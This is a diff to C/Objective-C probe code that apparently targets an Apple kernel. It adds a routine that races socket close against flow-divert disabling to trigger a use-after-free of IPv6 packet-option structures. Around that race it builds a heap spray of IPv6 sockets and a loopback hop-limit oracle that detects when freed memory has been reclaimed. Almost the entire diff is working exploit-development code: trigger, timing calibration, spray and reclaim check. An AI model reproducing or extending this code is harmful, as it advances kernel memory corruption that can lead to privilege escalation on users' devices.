@@ -918,15 +918,29 @@ static void *snd_closer_thread(void *arg) {
         int e = (r == 0) ? 0 : errno;
         atomic_store_explicit(&g_closer_errno, e, memory_order_relaxed);
         atomic_store_explicit(&g_c1_ns, snd_now_ns(), memory_order_relaxed);
-        if (atomic_load_explicit(&g_spray_mode, memory_order_relaxed)) {
+        int smode = atomic_load_explicit(&g_spray_mode, memory_order_relaxed);
+        if (smode) {
             int n = atomic_load_explicit(&g_pool_n, memory_order_relaxed);
             if (n > SND_POOL_N) n = SND_POOL_N;
             int ok = 0;
-            for (int i = 0; i < n; i++) {
-                int pfd = g_pool_fds[i];
-                if (pfd >= 0 &&
-                    setsockopt(pfd, IPPROTO_IP, IP_OPTIONS, g_spray_opts, (socklen_t)sizeof g_spray_opts) == 0) {
-                    ok++;
+            if (smode == 2) {
+                /* IPv6 pool: first setsockopt on a bare AF_INET6 socket
+                 * allocates struct ip6_pktopts (kalloc_type) with hlim=77. */
+                int h77 = 77;
+                for (int i = 0; i < n; i++) {
+                    int pfd = g_pool_fds[i];
+                    if (pfd >= 0 &&
+                        setsockopt(pfd, IPPROTO_IPV6, IPV6_UNICAST_HOPS, &h77, (socklen_t)sizeof h77) == 0) {
+                        ok++;
+                    }
+                }
+            } else {
+                for (int i = 0; i < n; i++) {
+                    int pfd = g_pool_fds[i];
+                    if (pfd >= 0 &&
+                        setsockopt(pfd, IPPROTO_IP, IP_OPTIONS, g_spray_opts, (socklen_t)sizeof g_spray_opts) == 0) {
+                        ok++;
+                    }
                 }
             }
             atomic_store_explicit(&g_spray_ok, ok, memory_order_relaxed);
@@ -1895,4 +1909,525 @@ void ProbeSndReclaim(void) {
     close(rx);
     close(kfd);
     [[ProbeLog shared] log:@"snduafR: end"];
+}
+
+// ---------------------------------------------------------------------------
+// IPv6 optp UAF probe helpers: udp6_output keeps optp = in6p->in6p_outputopts
+// (raw pointer, no ref) across socket_unlock(so,0) and ip6_output(m, optp,...).
+// in6_pcbdetach does ip6_freepcbopts(in6p_outputopts); in6p_outputopts=NULL.
+// So the same close-vs-disable race frees struct ip6_pktopts (kalloc_type).
+// Observable oracle on IPv6 loopback: opt->ip6po_hlim / tclass set the packet's
+// hop limit / traffic class; receiver gets them via IPV6_RECVHOPLIMIT/TCLASS.
+// ---------------------------------------------------------------------------
+#ifndef IPV6_TCLASS
+#define IPV6_TCLASS 36
+#endif
+#ifndef IPV6_UNICAST_HOPS
+#define IPV6_UNICAST_HOPS 4
+#endif
+#ifndef IPV6_RECVTCLASS
+#define IPV6_RECVTCLASS 35
+#endif
+#ifndef IPV6_RECVHOPLIMIT
+#define IPV6_RECVHOPLIMIT 37
+#endif
+#define SND_IPV6_HOPLIMIT_3542 47
+#define SND_IPV6_HOPLIMIT_2292 20
+
+struct snd_rx6count {
+    int total, rec1, rec2, other;
+    int rec1_h55, rec1_h77, rec1_hother;
+    int rec2_hlim, rec2_tclass;
+    int s1_h[4], s1_t[4], s1_n;
+    int s2_h[4], s2_t[4], s2_n;
+};
+
+static void snd_rx6_drain(int rx, struct snd_rx6count *c) {
+    memset(c, 0, sizeof *c);
+    c->rec2_hlim = -1;
+    c->rec2_tclass = -1;
+    for (int i = 0; i < 256; i++) {
+        uint8_t buf[2048];
+        union {
+            struct cmsghdr align;
+            uint8_t raw[512];
+        } ctl;
+        memset(&ctl, 0, sizeof ctl);
+        struct iovec iov;
+        iov.iov_base = buf;
+        iov.iov_len = sizeof buf;
+        struct msghdr mh;
+        memset(&mh, 0, sizeof mh);
+        mh.msg_iov = &iov;
+        mh.msg_iovlen = 1;
+        mh.msg_control = ctl.raw;
+        mh.msg_controllen = sizeof ctl.raw;
+        ssize_t n = recvmsg(rx, &mh, MSG_DONTWAIT);
+        if (n < 0) break;
+        c->total++;
+        int hlim = -1, tclass = -1;
+        for (struct cmsghdr *cm = CMSG_FIRSTHDR(&mh); cm != NULL; cm = CMSG_NXTHDR(&mh, cm)) {
+            if (cm->cmsg_level != IPPROTO_IPV6) continue;
+            if (cm->cmsg_type == SND_IPV6_HOPLIMIT_3542 || cm->cmsg_type == SND_IPV6_HOPLIMIT_2292) {
+                if (cm->cmsg_len >= CMSG_LEN(sizeof(int))) memcpy(&hlim, CMSG_DATA(cm), sizeof(int));
+            } else if (cm->cmsg_type == IPV6_TCLASS) {
+                if (cm->cmsg_len >= CMSG_LEN(sizeof(int))) memcpy(&tclass, CMSG_DATA(cm), sizeof(int));
+            }
+        }
+        if (n >= 1 && buf[0] == 0x41) {
+            c->rec1++;
+            if (hlim == 55) c->rec1_h55++;
+            else if (hlim == 77) c->rec1_h77++;
+            else c->rec1_hother++;
+            if (c->s1_n < 4) { c->s1_h[c->s1_n] = hlim; c->s1_t[c->s1_n] = tclass; c->s1_n++; }
+        } else if (n >= 1 && buf[0] == 0x42) {
+            c->rec2++;
+            if (c->s2_n == 0) { c->rec2_hlim = hlim; c->rec2_tclass = tclass; }
+            if (c->s2_n < 4) { c->s2_h[c->s2_n] = hlim; c->s2_t[c->s2_n] = tclass; c->s2_n++; }
+        } else {
+            c->other++;
+        }
+    }
+}
+
+static int snd_make_udp6(void) {
+    int u = socket(AF_INET6, SOCK_DGRAM, 0);
+    if (u < 0) return -1;
+    int sb = 32768;
+    (void)setsockopt(u, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
+    struct sockaddr_in6 a;
+    memset(&a, 0, sizeof a);
+    a.sin6_len = sizeof a;
+    a.sin6_family = AF_INET6;
+    a.sin6_addr = in6addr_any;
+    a.sin6_port = 0;
+    (void)bind(u, (struct sockaddr *)&a, sizeof a);
+    return u;
+}
+
+static int snd_set_v6_orig(int u, int tclass, int hlim) {
+    int tc = tclass, hl = hlim;
+    int r1 = setsockopt(u, IPPROTO_IPV6, IPV6_TCLASS, &tc, sizeof tc);
+    int e1 = errno;
+    int r2 = setsockopt(u, IPPROTO_IPV6, IPV6_UNICAST_HOPS, &hl, sizeof hl);
+    int e2 = errno;
+    if (r1 != 0) errno = e1;
+    else if (r2 != 0) errno = e2;
+    return (r1 == 0 && r2 == 0) ? 0 : -1;
+}
+
+static int snd_attach_group_token(int u, uint32_t unit) {
+    uint8_t tok[64];
+    size_t tl = 0;
+    uint32_t zero = 0;
+    tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+    uint32_t aggb = htonl(1u << (unit - 1));
+    tl += snd_put_tlv(tok + tl, 26, &aggb, 4);
+    return setsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl);
+}
+
+static void snd_loopback6_single(struct sockaddr_in6 *dst6, uint32_t group, int rx,
+                                 const char *tag, int tclass, int hlim) {
+    struct snd_rx6count c0;
+    snd_rx6_drain(rx, &c0);
+    int u = snd_make_udp6();
+    if (u < 0) {
+        [[ProbeLog shared] log:@"snduafR6: %s socket fail errno=%d", tag, errno];
+        return;
+    }
+    if (hlim >= 0 || tclass >= 0) {
+        if (hlim < 0) hlim = -1;
+        if (tclass < 0) tclass = -1;
+        int r;
+        if (tclass >= 0 && hlim >= 0) r = snd_set_v6_orig(u, tclass, hlim);
+        else {
+            int v = (hlim >= 0) ? hlim : 77;
+            int opt = (hlim >= 0) ? IPV6_UNICAST_HOPS : IPV6_UNICAST_HOPS;
+            r = setsockopt(u, IPPROTO_IPV6, opt, &v, sizeof v);
+        }
+        [[ProbeLog shared] log:@"snduafR6: %s setv6 tclass=%d hlim=%d -> ret=%d errno=%d(%s)",
+            tag, tclass, hlim, r, (r == 0 ? 0 : errno), (r == 0 ? "ok" : strerror(errno))];
+        if (r != 0) { close(u); return; }
+    }
+    if (snd_attach_group_token(u, group) != 0) {
+        [[ProbeLog shared] log:@"snduafR6: %s token fail errno=%d", tag, errno];
+        close(u);
+        return;
+    }
+    static uint8_t pay1[1024];
+    memset(pay1, 0x41, sizeof pay1);
+    errno = 0;
+    ssize_t sr = sendto(u, pay1, sizeof pay1, 0, (struct sockaddr *)dst6, sizeof *dst6);
+    [[ProbeLog shared] log:@"snduafR6: %s sendto(1024)->%zd errno=%d", tag, sr, errno];
+    usleep(100000);
+    struct snd_rx6count c;
+    snd_rx6_drain(rx, &c);
+    [[ProbeLog shared] log:@"snduafR6: %s rx total=%d rec1=%d h55=%d h77=%d hoth=%d sample_h=%d,%d,%d sample_t=%d,%d,%d",
+        tag, c.total, c.rec1, c.rec1_h55, c.rec1_h77, c.rec1_hother,
+        c.s1_n > 0 ? c.s1_h[0] : -1, c.s1_n > 1 ? c.s1_h[1] : -1, c.s1_n > 2 ? c.s1_h[2] : -1,
+        c.s1_n > 0 ? c.s1_t[0] : -1, c.s1_n > 1 ? c.s1_t[1] : -1, c.s1_n > 2 ? c.s1_t[2] : -1];
+    close(u);
+}
+
+void ProbeSndReclaim6(void) {
+    [[ProbeLog shared] log:@"snduafR6: start"];
+    snd_write_last(@"snduafR6: begin");
+
+    int ie = 0;
+    uint32_t fd_id = snd_resolve("com.apple.flow-divert", &ie);
+    [[ProbeLog shared] log:@"snduafR6: resolve flow-divert id=%u errno=%d", fd_id, ie];
+    if (!fd_id) return;
+    uint32_t kunit = 0;
+    int ce = 0;
+    int kfd = snd_connect_unit(fd_id, SND_FD_SENTINEL, &kunit, &ce);
+    [[ProbeLog shared] log:@"snduafR6: kctl connect sentinel -> %s fd=%d unit=%u errno=%d",
+        kfd >= 0 ? "OK" : "FAIL", kfd, kunit, ce];
+    if (kfd < 0) return;
+    snd_send_group_init(kfd, "init");
+
+    int rx = socket(AF_INET6, SOCK_DGRAM, 0);
+    if (rx < 0) {
+        [[ProbeLog shared] log:@"snduafR6: rx socket fail errno=%d", errno];
+        close(kfd);
+        return;
+    }
+    struct sockaddr_in6 rxaddr;
+    memset(&rxaddr, 0, sizeof rxaddr);
+    rxaddr.sin6_len = sizeof rxaddr;
+    rxaddr.sin6_family = AF_INET6;
+    rxaddr.sin6_addr = in6addr_loopback;
+    rxaddr.sin6_port = 0;
+    if (bind(rx, (struct sockaddr *)&rxaddr, sizeof rxaddr) != 0) {
+        [[ProbeLog shared] log:@"snduafR6: rx bind fail errno=%d", errno];
+        close(rx);
+        close(kfd);
+        return;
+    }
+    socklen_t rxl = sizeof rxaddr;
+    memset(&rxaddr, 0, sizeof rxaddr);
+    if (getsockname(rx, (struct sockaddr *)&rxaddr, &rxl) != 0) {
+        [[ProbeLog shared] log:@"snduafR6: rx getsockname fail errno=%d", errno];
+        close(rx);
+        close(kfd);
+        return;
+    }
+    int on = 1;
+    (void)setsockopt(rx, IPPROTO_IPV6, IPV6_RECVHOPLIMIT, &on, sizeof on);
+    (void)setsockopt(rx, IPPROTO_IPV6, IPV6_RECVTCLASS, &on, sizeof on);
+    int rx_rb = 4 << 20;
+    (void)setsockopt(rx, SOL_SOCKET, SO_RCVBUF, &rx_rb, sizeof rx_rb);
+    int rx_fl = fcntl(rx, F_GETFL, 0);
+    if (rx_fl >= 0) (void)fcntl(rx, F_SETFL, rx_fl | O_NONBLOCK);
+
+    struct sockaddr_in6 dst6;
+    memset(&dst6, 0, sizeof dst6);
+    dst6.sin6_len = sizeof dst6;
+    dst6.sin6_family = AF_INET6;
+    dst6.sin6_addr = in6addr_loopback;
+    dst6.sin6_port = rxaddr.sin6_port;
+    [[ProbeLog shared] log:@"snduafR6: rxport=%u", (unsigned)ntohs(rxaddr.sin6_port)];
+
+    // Find reactive flow-divert unit for IPv6.
+    uint32_t reactive_unit = 0;
+    static uint8_t cpay[2048];
+    memset(cpay, 0x43, sizeof cpay);
+    for (uint32_t unit = 1; unit < 31 && reactive_unit == 0; unit++) {
+        int su = snd_make_udp6();
+        if (su < 0) break;
+        if (snd_attach_group_token(su, unit) != 0) { close(su); continue; }
+        errno = 0;
+        ssize_t cs = sendto(su, cpay, 1024, 0, (struct sockaddr *)&dst6, sizeof dst6);
+        if (cs != 1024) { close(su); continue; }
+        usleep(80000);
+        int soerr = -1;
+        socklen_t sl = sizeof soerr;
+        (void)getsockopt(su, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+        uint8_t tb[160];
+        socklen_t tgl = sizeof tb;
+        errno = 0;
+        int tgr = getsockopt(su, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tb, &tgl);
+        errno = 0;
+        ssize_t v = sendto(su, cpay, 5, 0, (struct sockaddr *)&dst6, sizeof dst6);
+        [[ProbeLog shared] log:@"snduafR6: probe unit=%u token_attached soerr=%d tget=%d errno=%d send5=%zd",
+            unit, soerr, tgr, errno, v];
+        if (tgr != 0 && v == 5) reactive_unit = unit;
+        close(su);
+    }
+    [[ProbeLog shared] log:@"snduafR6: reactive_unit=%u", reactive_unit];
+    if (reactive_unit == 0) {
+        snd_write_last(@"snduafR6: no reactive unit");
+        close(rx);
+        close(kfd);
+        return;
+    }
+
+    // Validate hoplimit/tclass oracle with single-shot disables.
+    {
+        struct snd_rx6count rc0;
+        snd_rx6_drain(rx, &rc0);
+        snd_loopback6_single(&dst6, reactive_unit, rx, "loop6A", 0x2A, 55);
+        snd_loopback6_single(&dst6, reactive_unit, rx, "loop6B", -1, 77);
+        snd_rx6_drain(rx, &rc0);
+    }
+
+    // Calibration: socket has NO IPv6 options (in6p_outputopts==NULL) and we
+    // wait 1ms after flip before close, so calibration cannot trigger the UAF.
+    static uint8_t rpay1[2048], rpay2[2048];
+    memset(rpay1, 0x41, sizeof rpay1);
+    memset(rpay2, 0x42, sizeof rpay2);
+    uint64_t flip_min = ~0ull, flip_max = 0, flip_sum = 0;
+    int flip_n = 0;
+    for (int i = 0; i < 16; i++) {
+        int u = snd_make_udp6();
+        if (u < 0) break;
+        if (snd_attach_group_token(u, reactive_unit) != 0) { close(u); continue; }
+        uint64_t ts = snd_now_ns();
+        ssize_t s1 = sendto(u, rpay1, 1024, 0, (struct sockaddr *)&dst6, sizeof dst6);
+        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay2, 1024, 0, (struct sockaddr *)&dst6, sizeof dst6) : -1;
+        uint64_t te = snd_now_ns();
+        if (s1 != 1024 || s2 != 1024) { close(u); continue; }
+        uint64_t flip_t = 0;
+        for (;;) {
+            uint8_t tb[160];
+            socklen_t tgl = sizeof tb;
+            errno = 0;
+            int r = getsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tb, &tgl);
+            if (r != 0) { flip_t = snd_now_ns(); break; }
+            if (snd_now_ns() - te > 3000000ull) break;
+            for (int z = 0; z < 200; z++) snd_pause();
+        }
+        if (flip_t) {
+            uint64_t f_us = (flip_t - ts) / 1000;
+            if (f_us < flip_min) flip_min = f_us;
+            if (f_us > flip_max) flip_max = f_us;
+            flip_sum += f_us;
+            flip_n++;
+            if (i < 12) {
+                [[ProbeLog shared] log:@"snduafR6: calib %d sendto_ret_us=%llu flip_from_sig_us=%llu",
+                    i, (unsigned long long)((te - ts) / 1000), (unsigned long long)f_us];
+            }
+        } else {
+            [[ProbeLog shared] log:@"snduafR6: calib %d no flip within 3ms", i];
+        }
+        usleep(1000);
+        close(u);
+        usleep(2000);
+    }
+    [[ProbeLog shared] log:@"snduafR6: calib n=%d min_us=%llu max_us=%llu avg_us=%llu", flip_n,
+        (unsigned long long)(flip_n ? flip_min : 0), (unsigned long long)flip_max,
+        (unsigned long long)(flip_n ? flip_sum / (uint64_t)flip_n : 0)];
+    {
+        struct snd_rx6count rc0;
+        snd_rx6_drain(rx, &rc0);
+    }
+
+    // Pool of bare IPv6 UDP sockets; closer sets IPV6_UNICAST_HOPS=77 on each
+    // after close, allocating struct ip6_pktopts (same kalloc_type zone).
+    int pool_ok = 0;
+    for (int i = 0; i < SND_POOL_N; i++) {
+        g_pool_fds[i] = socket(AF_INET6, SOCK_DGRAM, 0);
+        if (g_pool_fds[i] >= 0) pool_ok++;
+    }
+    atomic_store(&g_pool_n, SND_POOL_N);
+    atomic_store(&g_spray_mode, 2);
+    atomic_store(&g_spray_ok, 0);
+    atomic_store(&g_c2_ns, 0);
+    [[ProbeLog shared] log:@"snduafR6: pool sockets ok=%d/%d", pool_ok, SND_POOL_N];
+    if (pool_ok == 0) { close(rx); close(kfd); return; }
+
+    atomic_store(&g_closer_req, 0);
+    atomic_store(&g_closer_done, 0);
+    atomic_store(&g_closer_stop, 0);
+    pthread_t cth;
+    if (pthread_create(&cth, NULL, snd_closer_thread, NULL) != 0) {
+        [[ProbeLog shared] log:@"snduafR6: pthread_create closer failed"];
+        close(rx);
+        close(kfd);
+        return;
+    }
+
+    uint64_t lo_us = 0, hi_us = 2000;
+    if (flip_n) {
+        lo_us = (flip_min > 200) ? flip_min - 200 : 0;
+        hi_us = flip_max + 400;
+        if (hi_us < lo_us + 200) hi_us = lo_us + 200;
+    }
+    if (hi_us > 5000) hi_us = 5000;
+    int nb = (int)((hi_us - lo_us) / 10);
+    if (nb < 8) nb = 8;
+    if (nb > SND_NBUCKET2) nb = SND_NBUCKET2;
+    uint64_t step_us = (hi_us - lo_us + (uint64_t)nb - 1) / (uint64_t)nb;
+    if (step_us < 1) step_us = 1;
+    [[ProbeLog shared] log:@"snduafR6: race start range=[%llu..%llu]us nb=%d step=%lluus reactive_unit=%u pool=%d",
+        (unsigned long long)lo_us, (unsigned long long)hi_us, nb, (unsigned long long)step_us,
+        reactive_unit, SND_POOL_N];
+    snd_write_last(@"snduafR6: race start");
+
+    struct snd_bstat bs[SND_NBUCKET2];
+    memset(bs, 0, sizeof bs);
+    uint64_t rounds = 0, token_fail = 0, send_fail = 0, close_err = 0, inside = 0, stuck = 0;
+    uint64_t cb_all[5] = {0};
+    uint64_t spray_ok_sum = 0, spray_n = 0, spray_zero = 0;
+    uint64_t rx1 = 0, rx1_h55 = 0, rx1_h77 = 0, rx1_hoth = 0, rx2 = 0, rxother = 0;
+    double t_start = snd_now_s();
+    double t_end = t_start + SND_MAX_SECS;
+    double t_last_log = t_start;
+    int seq = 0;
+    uint64_t tfail_logged = 0, optfail_logged = 0, detail_logs = 0;
+
+    while (snd_now_s() < t_end) {
+        int u = snd_make_udp6();
+        if (u < 0) { token_fail++; continue; }
+        if (snd_set_v6_orig(u, 0x2A, 55) != 0) {
+            token_fail++;
+            if (optfail_logged < 8) {
+                optfail_logged++;
+                [[ProbeLog shared] log:@"snduafR6: set_v6_orig fail errno=%d(%s) round=%llu",
+                    errno, strerror(errno), rounds];
+            }
+            close(u);
+            if (token_fail > 2000) break;
+            continue;
+        }
+        if (snd_attach_group_token(u, reactive_unit) != 0) {
+            token_fail++;
+            if (tfail_logged < 8) {
+                tfail_logged++;
+                [[ProbeLog shared] log:@"snduafR6: token FAIL errno=%d(%s) round=%llu",
+                    errno, strerror(errno), rounds];
+            }
+            close(u);
+            if (token_fail > 2000) break;
+            continue;
+        }
+
+        int b = (int)(rounds % (uint64_t)nb);
+        uint64_t jit = (uint64_t)(rand() % (int)(step_us * 1000));
+        uint64_t delay_ns = (lo_us + (uint64_t)b * step_us) * 1000 + jit;
+        if (delay_ns > hi_us * 1000) delay_ns = hi_us * 1000;
+        int bidx = (int)((delay_ns / 1000 - lo_us) / step_us);
+        if (bidx < 0) bidx = 0;
+        if (bidx >= nb) bidx = nb - 1;
+
+        atomic_store_explicit(&g_closer_fd, u, memory_order_relaxed);
+        atomic_store_explicit(&g_closer_delay_ns, delay_ns, memory_order_relaxed);
+        uint64_t tsig = snd_now_ns();
+        atomic_store_explicit(&g_sig_ns, tsig, memory_order_relaxed);
+        int myseq = ++seq;
+        atomic_store_explicit(&g_closer_req, myseq, memory_order_release);
+
+        errno = 0;
+        ssize_t s1 = sendto(u, rpay1, 1024, 0, (struct sockaddr *)&dst6, sizeof dst6);
+        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay2, 1024, 0, (struct sockaddr *)&dst6, sizeof dst6) : -1;
+        uint64_t tret = snd_now_ns();
+        if (s1 != 1024 || s2 != 1024) send_fail++;
+
+        uint64_t w0 = snd_now_ns();
+        int done;
+        for (;;) {
+            done = atomic_load_explicit(&g_closer_done, memory_order_acquire);
+            if (done == myseq) break;
+            if (snd_now_ns() - w0 > 60000000ull) break;
+            snd_pause();
+        }
+        if (done != myseq) {
+            stuck++;
+            [[ProbeLog shared] log:@"snduafR6: closer STUCK seq=%d round=%llu fd=%d delay=%lluns",
+                myseq, rounds, u, (unsigned long long)delay_ns];
+            break;
+        }
+        uint64_t tc0 = atomic_load_explicit(&g_c0_ns, memory_order_relaxed);
+        uint64_t tc1 = atomic_load_explicit(&g_c1_ns, memory_order_relaxed);
+        uint64_t tc2 = atomic_load_explicit(&g_c2_ns, memory_order_relaxed);
+        int cerr = atomic_load_explicit(&g_closer_errno, memory_order_relaxed);
+        int sok = atomic_load_explicit(&g_spray_ok, memory_order_relaxed);
+
+        double send_us = (double)(tret - tsig) / 1000.0;
+        double close_us = (double)(tc1 - tc0) / 1000.0;
+        double spray_us = (tc2 >= tc1) ? (double)(tc2 - tc1) / 1000.0 : 0.0;
+        int is_inside = (tc1 <= tret);
+        if (is_inside) inside++;
+        if (cerr != 0) {
+            close_err++;
+            if (close_err <= 8) {
+                [[ProbeLog shared] log:@"snduafR6: close errno=%d(%s) round=%llu fd=%d",
+                    cerr, strerror(cerr), rounds, u];
+            }
+            close(u);
+        }
+        struct snd_bstat *st = &bs[bidx];
+        st->n++;
+        if (is_inside) st->inside++;
+        if (s1 != 1024 || s2 != 1024) st->send_err++;
+        if (cerr != 0) st->close_err++;
+        st->cb[snd_cbucket(close_us)]++;
+        st->sum_send_us += (uint64_t)send_us;
+        st->sum_close_us += (uint64_t)close_us;
+        cb_all[snd_cbucket(close_us)]++;
+        spray_ok_sum += (uint64_t)(sok > 0 ? sok : 0);
+        spray_n++;
+        if (sok <= 0) spray_zero++;
+
+        usleep(400);
+        struct snd_rx6count rc;
+        snd_rx6_drain(rx, &rc);
+        rx1 += (uint64_t)rc.rec1;
+        rx1_h55 += (uint64_t)rc.rec1_h55;
+        rx1_h77 += (uint64_t)rc.rec1_h77;
+        rx1_hoth += (uint64_t)rc.rec1_hother;
+        rx2 += (uint64_t)rc.rec2;
+        rxother += (uint64_t)rc.other;
+
+        if (detail_logs < 40) {
+            detail_logs++;
+            [[ProbeLog shared] log:@"snduafR6: r=%llu delay=%.1fus send=%.1fus cstart=%+.1f cend=%+.1f close=%.1fus spray=%.1fus sok=%d r1=%d h55=%d h77=%d hoth=%d s1h=%d,%d,%d s1t=%d,%d,%d r2=%d s2h=%d s2t=%d",
+                rounds, (double)delay_ns / 1000.0, send_us,
+                ((double)tc0 - (double)tsig) / 1000.0, ((double)tc1 - (double)tsig) / 1000.0,
+                close_us, spray_us, sok, rc.rec1, rc.rec1_h55, rc.rec1_h77, rc.rec1_hother,
+                rc.s1_n > 0 ? rc.s1_h[0] : -1, rc.s1_n > 1 ? rc.s1_h[1] : -1, rc.s1_n > 2 ? rc.s1_h[2] : -1,
+                rc.s1_n > 0 ? rc.s1_t[0] : -1, rc.s1_n > 1 ? rc.s1_t[1] : -1, rc.s1_n > 2 ? rc.s1_t[2] : -1,
+                rc.rec2, rc.rec2_hlim, rc.rec2_tclass];
+        }
+
+        rounds++;
+        double tn = snd_now_s();
+        if (tn - t_last_log >= 1.0) {
+            t_last_log = tn;
+            [[ProbeLog shared] log:@"snduafR6: t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu spray_avg=%.1f spray_zero=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu rx2=%llu rxother=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
+                tn - t_start, rounds, token_fail, send_fail, close_err, inside,
+                spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero,
+                rx1, rx1_h55, rx1_h77, rx1_hoth, rx2, rxother,
+                cb_all[0], cb_all[1], cb_all[2], cb_all[3], cb_all[4]];
+            snd_write_last([NSString stringWithFormat:@"snduafR6: t=%.0fs rounds=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu rx2=%llu",
+                tn - t_start, rounds, rx1, rx1_h55, rx1_h77, rx1_hoth, rx2]);
+        }
+    }
+
+    atomic_store(&g_spray_mode, 0);
+    atomic_store(&g_closer_stop, 1);
+    atomic_fetch_add(&g_closer_req, 1);
+    pthread_join(cth, NULL);
+
+    [[ProbeLog shared] log:@"snduafR6: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu spray_avg=%.1f spray_zero=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu rx2=%llu rxother=%llu",
+        rounds, token_fail, send_fail, close_err, inside, stuck,
+        spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero,
+        rx1, rx1_h55, rx1_h77, rx1_hoth, rx2, rxother];
+    for (int i = 0; i < nb; i++) {
+        struct snd_bstat *st = &bs[i];
+        if (!st->n) continue;
+        [[ProbeLog shared] log:@"snduafR6: bucket6 %d delay~%llu-%lluus n=%llu inside=%llu sfail=%llu cerr=%llu close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu avg_send=%.1f avg_close=%.1f",
+            i, (unsigned long long)(lo_us + (uint64_t)i * step_us),
+            (unsigned long long)(lo_us + (uint64_t)(i + 1) * step_us),
+            st->n, st->inside, st->send_err, st->close_err,
+            st->cb[0], st->cb[1], st->cb[2], st->cb[3], st->cb[4],
+            st->n ? (double)st->sum_send_us / (double)st->n : 0.0,
+            st->n ? (double)st->sum_close_us / (double)st->n : 0.0];
+    }
+    for (int i = 0; i < SND_POOL_N; i++) {
+        if (g_pool_fds[i] >= 0) close(g_pool_fds[i]);
+    }
+    snd_write_last(@"snduafR6: done");
+    close(rx);
+    close(kfd);
+    [[ProbeLog shared] log:@"snduafR6: end"];
 }
